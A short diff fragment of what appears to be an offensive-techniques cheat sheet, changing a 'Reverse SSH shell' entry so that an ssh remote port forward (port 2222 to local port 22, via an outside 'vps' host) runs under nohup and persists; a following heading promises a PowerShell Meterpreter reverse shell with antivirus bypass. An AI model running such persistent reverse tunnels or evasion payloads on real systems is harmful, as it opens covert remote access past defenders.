@@ -2,7 +2,7 @@
 
 ## Reverse SSH shell
 ```
-ssh user@vps -p 22 -f -N -R 2222:127.0.0.1:22
+nohup ssh user@vps -p 22 -f -N -R 2222:127.0.0.1:22
 ```
 
 ## Powershell Meterpreter Reverse shell (Antivirus Bypass)
